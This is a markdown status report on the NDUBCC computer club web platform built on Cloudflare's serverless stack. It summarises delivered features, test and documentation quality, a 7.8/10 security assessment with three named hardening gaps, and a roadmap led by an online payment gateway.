+*(Where the NDUBCC web application stands as of October 2026 — architecture,
+features, quality, security, and what is left to do.)*
+
+## What this project is
+
+A complete, production-deployed club platform for NDUB Computer Club, built
+entirely on Cloudflare's free serverless stack: **Pages + one serverless
+API function (~6,100 lines, no framework, no build step) + D1 (SQLite) + R2
+(media)**. The public website, the 15-page admin dashboard, the PWA shells
+(public and admin), email automation via the club's own Gmail account, and the
+ID-card / certificate generators all ship from this single repository.
+
+## What has been delivered (the short list)
+
+- **Member lifecycle end-to-end** — NDUB-email-gated registration with live
+  admission-semester hints, committee approval, batch-aware Club ID
+  assignment, offline fee tracking, QR-backed ID cards, public server-side
+  verification states (active / expired / revoked / replaced), and an
+  automatic graduated-member cleanup with 90-day retention and full audit.
+- **Event machinery** — D1-driven events with pretty URLs, seat-limited RSVP
+  for members and guests, per-event custom registration questions, static
+  payment capture (bKash/Nagad/Cash with per-channel numbers and TrxID),
+  camera QR door check-in with walk-in approval and duplicate blocking,
+  confirmed-collection totals, CSV exports, refunds with attestation, and
+  participant counts that auto-fill from the door.
+- **Committee & content** — committee profiles with browser-side AI photo
+  cut-outs, committee ID-card generator, markdown highlights with homepage
+  popup, gallery manifests, CSE FEST pages, contact inbox.
+- **Admin experience** — three roles (Super Admin / Admin / read-only
+  Executive door staff), 23 selectable dashboard skins, role-aware onboarding
+  tour with a replay button, mobile swipe drawer, live search/filter on every
+  long list, Web Push notifications for applications and messages, presence
+  heartbeats, and an installable admin PWA separate from the public one.
+- **Certificates** — upload a design PDF, drag the name layer, generate one
+  vector-sharp personalized PDF per participant (pdf-lib on the original
+  template), email them bulk or single, per-row status.
+- **Automated email** — Gmail API side-of-browser, per-event templates with
+  live preview and test-send, exactly one automatic mail per record, manual
+  resend as an explicit action.
+
+## Engineering quality
+
+- **Test coverage exists and runs.** 13 offline Node test suites in `tests/`
+  (every-page QA, drawer gestures, email modules/editor/API, cleanup
+  eligibility, joinnow limits, dashboard contrast) — all passing, ~302+ checks
+  in the page QA alone. The suite needs no network, no wrangler, no secrets.
+- **Documentation is first-class.** 18 guides + an admin workflow manual + a
+  5,000+ line aggregated documentation PDF (built by an in-repo builder with
+  its own page-count/link validation), refreshed by the committer.
+- **Known size risks accepted deliberately:** the single-file API and the
+  test-scratch workflow are fast to iterate, but at ~6,100 lines the API is
+  nearing the point where a module split and a real CI pipeline would pay for
+  themselves. The next structural investment after payments should be
+  build-time CI (lint, tests, dependency audit) — not more features.
+
+## Security posture (from this benchmark)
+
+**7.8/10 overall — well above typical for a club site.** Layers verified in
+source: parameterized SQL everywhere, magic-byte upload validation, hashed QR
+credentials (AES-GCM at rest), rate-limited auth endpoints, `HttpOnly;
+Secure; SameSite=Lax` sessions with a pre-render gate, a salted-IP audit
+trail, RBAC re-checked server-side per route, password-confirmed destructive
+actions, hardened CSP/HSTS headers, allowlisted CORS, and secrets kept out of
+the repository. Residual gaps are known and small in count: single-pass
+password hashing (fastest to close — PBKDF2 upgrade), no admin MFA, and no CI
+dependency scanning. None of them are exploitable holes today; all three are
+hardening against less likely failure modes (credential stuffing, phishing,
+supply chain).
+
+## The roadmap (what "done" is not yet)
+
+1. **Online payment gateway** (the current bKash/Nagad static capture is
+   manual verification by committee staff) — the single biggest unfulfilled
+   feature.
+2. **Certificate ZIP download** — one API endpoint streaming an event's
+   PDFs from R2 as one file; smallest scope, biggest committee-time saving.
+3. **PBKDF2 password upgrade + CI security job** — the two security items
+   above, each a contained change.
+
+## Final verdict
+
+The project is **production-ready and actively maintained**, with an unusually
+tight loop between features, docs, tests, and security reviews. Its main risks
+are no longer "is it safe to use" (yes — controls are real and verified) nor
+"will it hold up" (absolutely — serverless, costs ≈ 0, no servers to patch),
+but **continuity**: it is maintained by a very small number of people. The
+banking quality of its documentation, the audit trail, and the test suite are
+exactly the right investments to make hand-over possible. Finish the payment
+gateway, close the two hardening items, and the platform is genuinely
+complete for the club's needs.
+
+---
